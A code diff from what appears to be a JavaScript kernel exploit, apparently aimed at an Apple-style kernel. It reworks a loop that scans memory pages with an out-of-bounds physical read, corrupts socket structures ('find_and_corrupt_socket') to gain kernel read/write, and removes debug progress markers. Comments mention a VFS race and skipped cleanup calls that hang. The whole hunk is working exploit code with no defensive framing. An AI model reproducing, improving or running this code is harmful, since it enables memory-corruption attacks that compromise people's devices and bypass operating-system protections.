@@ -1427,16 +1427,14 @@
         uwrite64(_marker_surface + 0x3F08n, 0x4d4c4b0000000000n + (s << 40n)); // "MLK<s>\0\0"
         surface_mlock(search_mapping_address, search_mapping_size);
         uwrite64(_marker_surface + 0x3F08n, 0x53434e0000000000n + (s << 40n)); // "SCN<s>\0\0"
-        let seeking_offset = 0n;
-        while (seeking_offset < search_mapping_size) {
+        let n_pages = search_mapping_size / PAGE_SIZE;
+        for (let page_idx = 0n; page_idx < n_pages; page_idx += 1n) {
+          let seeking_offset = page_idx * PAGE_SIZE;
           kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
-          uwrite64(_marker_surface + 0x3F08n, 0x4b52573100000000n + (seeking_offset << 32n));
+          uwrite64(_marker_surface + 0x3F08n, 0x4b52573100000000n + (page_idx << 32n));
           let fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
           uwrite64(_marker_surface + 0x3F08n, 0x4b52573300000000n);
           uwrite64(_marker_surface + 0x3F68n, fac_result);
-          uwrite64(_marker_surface + 0x3F08n, 0x4b52573400000000n); // "KRW4" — after fac_result write
-          seeking_offset += PAGE_SIZE;
-          uwrite64(_marker_surface + 0x3F08n, 0x4b52573500000000n); // "KRW5" — after seeking_offset
         }
         // Skip mach_vm_deallocate (hangs) — let kernel cleanup on exit
         // Skip mach_port_deallocate too — can hang after VFS race
